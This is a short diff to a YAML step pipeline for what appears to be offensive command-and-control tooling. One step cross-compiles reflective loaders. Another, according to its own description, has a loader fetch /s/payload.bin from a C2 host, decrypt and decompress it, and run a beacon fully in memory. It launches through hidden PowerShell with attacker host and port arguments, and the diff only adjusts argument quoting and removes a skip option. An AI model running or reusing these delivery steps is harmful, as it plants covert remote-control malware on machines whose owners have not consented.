@@ -123,7 +123,6 @@ steps:
   phase: c2
   description: Build the LZSS tools and cross-compile the reflective loaders (mingw-w64).
   run: make -C external/.exploit/CompressLoader all
-  skip_if_exists: external/.exploit/CompressLoader/loader4.exe
   timeout: 900
 - id: stage_wrap
   phase: c2
@@ -162,7 +161,7 @@ steps:
     fetch /s/payload.bin from the C2, decrypt, decompress and reflectively execute
     the beacon fully in memory.'
   run: winbox exec --timeout 120 powershell -c Start-Process Z:\{loader} -ArgumentList
-    {lhost},{http_port},/s/payload.bin,{fluctuation} -WindowStyle Hidden
+    '{lhost}','{http_port}','/s/payload.bin','{fluctuation}' -WindowStyle Hidden
   when: deliver == 'winbox' and mode == 'two_stage'
   timeout: 360
 - id: deliver_direct
